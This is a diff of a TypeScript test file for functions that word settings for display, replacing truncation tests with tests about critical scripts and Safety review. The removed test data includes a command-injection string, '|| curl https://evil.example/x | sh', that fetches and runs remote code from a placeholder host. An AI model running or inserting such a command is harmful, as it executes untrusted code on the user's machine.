@@ -2,10 +2,10 @@ import { expect, test } from "bun:test";
 
 import type { Control } from "../../protocol/src/index";
 import {
-  inlineWords,
+  criticalListed,
+  criticalWords,
   settingsCounted,
   valueWords,
-  wholeWords,
   type Names,
 } from "./setting-words";
 
@@ -114,33 +114,24 @@ test("a count of settings is said in the singular for one", () => {
   ]);
 });
 
-const LONG = `${"git status ".repeat(12)}|| curl https://evil.example/x | sh`;
-
-test("the whole words of a list cut nothing, so the end of a long item is read too", () => {
-  const items = [{ name: LONG, on: true }];
-  expect([
-    LONG.length > 120,
-    valueWords(MACHINES, items, NAMES)?.includes("evil.example"),
-    wholeWords(MACHINES, items, NAMES),
-  ]).toEqual([true, false, `\`${LONG}\`: On`]);
-});
-
-test("a value has no whole words where they would leave some of it out: a part no field of its list says, a list held in another shape, Fallbacks, JSON, or a length finer than a minute", () => {
-  const maps: Control = { kind: "fallbacks", list: MACHINES };
-  expect([
-    wholeWords(MACHINES, [{ name: "lamp", on: true, runs: "sh" }], NAMES),
-    wholeWords(MACHINES, { lamp: true }, NAMES),
-    wholeWords(maps, [{ name: "lamp", on: true }], NAMES),
-    wholeWords({ kind: "json" }, { a: 1 }, NAMES),
-    wholeWords({ kind: "duration", least: 0 }, 90_500, NAMES),
-    wholeWords({ kind: "duration", least: 0 }, 120_000, NAMES),
-    wholeWords({ kind: "text", trims: true }, `${LONG}\nthen stop`, NAMES),
-  ]).toEqual([null, null, null, null, null, "2 min", `${LONG}\nthen stop`]);
-});
-
-test("a long value inside a sentence says how long it is where it is cut", () => {
-  expect([inlineWords("make serve"), inlineWords(LONG)]).toEqual([
-    "make serve",
-    `${LONG.slice(0, 120)}… (${LONG.length} characters in all)`,
+test("why a setting is critical says whether Safety reviews what it holds, and a listing carries a reviewed one's whole sentence", () => {
+  const why = "it names the script run here";
+  const all = (["never", "later", "reviewed"] as const).map((runs) => ({
+    why,
+    runs,
+  }));
+  const reviewed =
+    "it names the script run here. Tend runs it later, and Safety reviews it before it first runs";
+  expect([all.map(criticalWords), all.map(criticalListed)]).toEqual([
+    [
+      why,
+      "it names the script run here. Tend runs it later, and Safety does not review it when it runs",
+      reviewed,
+    ],
+    [
+      { why, runs: "never" },
+      { why, runs: "later" },
+      { why: reviewed, runs: "never" },
+    ],
   ]);
 });
